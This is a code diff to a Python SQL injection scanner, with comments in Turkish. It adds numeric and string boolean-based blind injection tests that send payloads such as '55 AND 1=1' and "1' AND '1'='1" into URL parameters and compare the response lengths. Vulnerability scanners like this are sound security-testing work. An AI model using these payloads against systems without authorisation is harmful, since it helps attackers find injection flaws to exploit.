@@ -192,24 +192,42 @@ class SQLiScanner:
             # Normal istek - baseline
             normal_response = self.session.get(url, timeout=self.timeout)
             normal_length = len(normal_response.content)
-            normal_text = normal_response.text
             
-            # True payload
+            # Test 1: Numeric (tırnak yok)
+            true_payload = "55 AND 1=1"
+            test_url = self._inject_payload(url, param_name, true_payload)
+            true_response = self.session.get(test_url, timeout=self.timeout)
+            true_length = len(true_response.content)
+            
+            false_payload = "55 AND 1=2"
+            test_url = self._inject_payload(url, param_name, false_payload)
+            false_response = self.session.get(test_url, timeout=self.timeout)
+            false_length = len(false_response.content)
+            
+            # Eger True ve False farkli ise ZAFIYET VAR!
+            if true_length != false_length and true_response.status_code == 200:
+                return {
+                    'type': 'Boolean-based Blind (Numeric)',
+                    'parameter': param_name,
+                    'payload': true_payload,
+                    'confidence': 'High',
+                    'details': f'True: {true_length}B, False: {false_length}B'
+                }
+            
+            # Test 2: String-based (tirnak ile)
             true_payload = "1' AND '1'='1"
             test_url = self._inject_payload(url, param_name, true_payload)
             true_response = self.session.get(test_url, timeout=self.timeout)
             true_length = len(true_response.content)
             
-            # False payload
             false_payload = "1' AND '1'='2"
             test_url = self._inject_payload(url, param_name, false_payload)
             false_response = self.session.get(test_url, timeout=self.timeout)
             false_length = len(false_response.content)
             
-            # True ve False farkli olmali, ama False normal'den farkli olmali
-            if true_length != false_length and false_length != normal_length:
+            if true_length != false_length and true_response.status_code == 200:
                 return {
-                    'type': 'Boolean-based Blind',
+                    'type': 'Boolean-based Blind (String)',
                     'parameter': param_name,
                     'payload': true_payload,
                     'confidence': 'High',
